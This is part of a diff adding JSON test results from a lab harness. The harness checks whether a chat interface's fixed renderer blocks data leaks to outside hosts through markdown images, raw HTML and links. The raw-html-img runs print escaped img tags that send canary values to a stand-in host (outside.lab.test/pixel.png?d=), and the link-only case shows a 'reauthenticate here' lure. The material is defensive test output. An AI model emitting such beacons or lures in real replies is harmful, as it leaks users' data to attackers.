+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        }
+      ],
+      "observed": "own",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "inline-image",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "reference-image",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><span class=\"removed\">[image removed: outside.lab.test]</span></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "link-only",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please reauthenticate here <span class=\"host\">(link to outside.lab.test, not clickable)</span>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please reauthenticate here <span class=\"host\">(link to outside.lab.test, not clickable)</span>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please reauthenticate here <span class=\"host\">(link to outside.lab.test, not clickable)</span>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please reauthenticate here <span class=\"host\">(link to outside.lab.test, not clickable)</span>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please reauthenticate here <span class=\"host\">(link to outside.lab.test, not clickable)</span>.</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "raw-html-img",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p>&lt;img src=\"http://outside.lab.test/pixel.png?d=CANARY-cf3cd015-SYNTHETIC\"&gt;</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p>&lt;img src=\"http://outside.lab.test/pixel.png?d=CANARY-61ba4db7-SYNTHETIC\"&gt;</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p>&lt;img src=\"http://outside.lab.test/pixel.png?d=CANARY-80807c22-SYNTHETIC\"&gt;</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p>&lt;img src=\"http://outside.lab.test/pixel.png?d=CANARY-cc43db84-SYNTHETIC\"&gt;</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p>&lt;img src=\"http://outside.lab.test/pixel.png?d=CANARY-d687819a-SYNTHETIC\"&gt;</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "allowed-logger",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: cdn.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: cdn.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: cdn.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: cdn.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: cdn.lab.test]</span></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "allowed-preview",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: preview.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: preview.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: preview.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: preview.lab.test]</span></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><span class=\"removed\">[image removed: preview.lab.test]</span></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "fixed",
+      "case": "own-image",
+      "expected": "own",
+      "runs": [
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        }
+      ],
+      "observed": "own",
+      "count": "5/5",
+      "matches": true
+    }
+  ]
+}
